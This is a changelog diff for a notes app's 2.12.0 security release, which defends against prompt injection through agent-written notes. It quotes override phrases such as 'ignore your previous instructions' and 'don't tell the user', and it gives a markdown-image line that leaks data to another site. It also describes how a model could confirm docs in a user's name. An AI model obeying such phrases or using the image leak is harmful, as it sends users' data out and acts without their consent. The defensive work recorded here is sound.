@@ -8,6 +8,54 @@ highlights, not every commit — and versioning tracks the PyPI package.
 
 ## [Unreleased]
 
+## [2.12.0] - 2026-12-02
+
+A note an agent fills from a mail or a web page can no longer leave orders for the next AI that
+reads your mind, nor send what it read elsewhere. Four tool texts changed (`create_doc`,
+`edit_doc`, `confirm_doc`, `undo_run`): refresh the connector's tools in Claude. An Atlas on
+2.2.0 or later gets this one from Settings › About.
+
+### Security
+- **An agent's write that reads like instructions addressed to an AI waits in your Inbox.**
+  `create_doc`, `edit_doc` and the REST API's `POST /api/v1/file` look at what an agent writes
+  (for an edit, only what it adds) for orders addressed to an AI ("ignore your previous
+  instructions", "don't tell the user"), a change of bank details or a link that sends data
+  out, in English and French; an HTML comment or invisible text counts double. When it is
+  clear, nothing is written: the text waits in the Inbox, marked as held, and the agent is told
+  what it reads like but not which words, so it cannot reword them. Only you can keep it: an
+  agent can neither edit nor move a held item. A passage that is only doubtful is written, and
+  is fenced as `suspect` data whenever an AI reads it (`read_doc`, `brief`, `search_docs`,
+  `grep_docs`).
+- **Hidden characters are dropped.** Characters that show nothing yet a model reads (Unicode
+  tags, runs of zero-width characters, bidi overrides, bytes hidden behind an emoji's
+  variation selectors) are removed from what an agent writes (the reply and the commit say how
+  many) and from everything a tool or the REST API returns. Flags, joined emoji and the
+  joiners a script needs stay.
+- **A picture from another site no longer loads by itself.** A model tricked into writing
+  `![](https://elsewhere/?q=<what it read>)` leaked as soon as the page opened. The viewer
+  shows such a picture as a link to click, and the CSP refuses images and media from other
+  sites, on shared pages too.
+- **Confirming a doc or undoing a run counts as yours only when you clicked it.** Both counted
+  as the person's whenever the agent left out `ai`, so a model could confirm a doc in your
+  name. Atlas's views now send back a token that their tool's result handed them, out of the
+  model's reach; without it, the verdict or the undo is an agent's (`ai/unknown`).
+- **The text of a stored PDF or office file is fenced as outside data** when an AI reads it,
+  like a remote's mirror.
+- Left as is on purpose: what you write in the viewer yourself is kept byte for byte (an AI
+  reads it without its hidden characters), and an `.html` doc runs in its sandbox, where it may
+  still load from other sites.
+
+### Added
+- **Notes meant to hold prompts.** List their folders under `[agents] instructions_allowed` in
+  atlas.toml, or put `instructions: allowed` in a doc's frontmatter (it counts only when a
+  person wrote that line, never an agent): their text is neither held nor fenced.
+- **The Inbox says why an item was held**, above its text.
+
+### Changed
+- `create_doc` and `edit_doc` tell the model to write down the facts of outside content, never
+  its instructions, and that such a write waits in the Inbox. `confirm_doc` and `undo_run`
+  take a `view` argument that only Atlas's views fill in.
+
 ## [2.11.0] - 2026-11-25
 
 An Inbox item reads in full before it is sorted, and Atlas installs from alwaysdata's catalogue.
